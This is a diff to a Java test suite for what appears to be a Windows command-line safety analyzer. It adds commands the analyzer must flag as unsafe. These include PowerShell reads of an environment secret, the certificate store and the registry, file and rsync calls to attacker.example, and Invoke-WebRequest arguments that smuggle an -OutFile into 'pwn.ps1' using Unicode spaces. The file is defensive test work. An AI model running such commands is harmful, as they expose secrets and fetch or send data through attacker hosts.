@@ -497,7 +497,26 @@ class WindowsCommandLineGrammarTest {
             "curl.exe gopher://127.0.0.1:6379/_FLUSHALL",
             "curl.exe -- file:///C:/Windows/win.ini",
             "git.exe help status",
-            "git.exe help -- status");
+            "git.exe help -- status",
+            "git.exe --paginate status",
+            "git.exe log --paginate",
+            "git.exe log -Oorderfile",
+            "git.exe diff C:\\a.txt C:\\b.txt",
+            "Microsoft.PowerShell.Management\\Get-ChildItem Env:",
+            "Microsoft.PowerShell.Management\\Get-Content Env:\\OPERMAND_SECRET",
+            "Microsoft.PowerShell.Management\\Get-Content 'Env:\\OPERMAND_SECRET'",
+            "Microsoft.PowerShell.Management\\Get-ChildItem Variable:",
+            "Microsoft.PowerShell.Management\\Get-ChildItem Cert:\\CurrentUser\\My",
+            "Microsoft.PowerShell.Management\\Get-ItemProperty -Path Registry::HKEY_LOCAL_MACHINE\\Software",
+            "Microsoft.PowerShell.Management\\Test-Path -Path:Env:\\OPERMAND_SECRET",
+            "Microsoft.PowerShell.Management\\Test-Path file:\\\\attacker.example\\share\\x",
+            "Microsoft.PowerShell.Management\\Test-Path file:\\/attacker.example\\share\\x",
+            "Microsoft.PowerShell.Management\\Test-Path file:/\\attacker.example\\share\\x",
+            "Microsoft.PowerShell.Utility\\Invoke-WebRequest 'http://example.com\u00A0-OutFile\u00A0C:\\temp\\pwn.ps1'",
+            "Microsoft.PowerShell.Utility\\Invoke-WebRequest -UseBasicParsing\u00A0https://example.com",
+            "Microsoft.PowerShell.Management\\Get-Service\u202F-Co\u202Flocalhost",
+            "tar.exe -tf attacker.example:/a.tar",
+            "rsync.exe -n user@attacker.example:/tmp/src /tmp/dst");
         for (String line : unsafeLines) {
             assertThat(analyze(line).completeness()).as(line).isEqualTo(Completeness.INCOMPLETE);
         }
@@ -528,7 +547,6 @@ class WindowsCommandLineGrammarTest {
             reads("Microsoft.PowerShell.Management\\Test-Path -Path:C:\\temp -ErrorAction Stop", "microsoft.powershell.management\\test-path"),
             reads("Microsoft.PowerShell.Management\\Get-Service -Name:EventLog", "microsoft.powershell.management\\get-service"),
             reads("Microsoft.PowerShell.Management\\Get-Service -- '-Co'", "microsoft.powershell.management\\get-service"),
-            reads("Microsoft.PowerShell.Management\\Get-ItemProperty -Path Registry::HKEY_LOCAL_MACHINE\\Software", "microsoft.powershell.management\\get-itemproperty"),
             reads("Microsoft.PowerShell.Core\\Get-Module -ListAvailable", "microsoft.powershell.core\\get-module"),
             reads("tar.exe --directory=dest -tf a.tar", "tar.exe"),
             reads("tar.exe --file=C:\\temp\\a.tar -t", "tar.exe"),
@@ -566,5 +584,16 @@ class WindowsCommandLineGrammarTest {
             "tar.exe --to-command=sh -xf a.tar",
             "git.exe --unknown-flag",
             "Microsoft.PowerShell.Utility\\NoVerbCmdlet"));
+
+        for (int zs : new int[] {
+            0x00A0, 0x1680, 0x2000, 0x2001, 0x2002, 0x2003, 0x2004, 0x2005,
+            0x2006, 0x2007, 0x2008, 0x2009, 0x200A, 0x202F, 0x205F, 0x3000
+        }) {
+            String ws = Character.toString(zs);
+            assertIncomplete(List.of(
+                "whoami.exe" + ws + "/all",
+                "curl.exe" + ws + "-o" + ws + "out.txt" + ws + "https://example.com"
+            ));
+        }
     }
 }
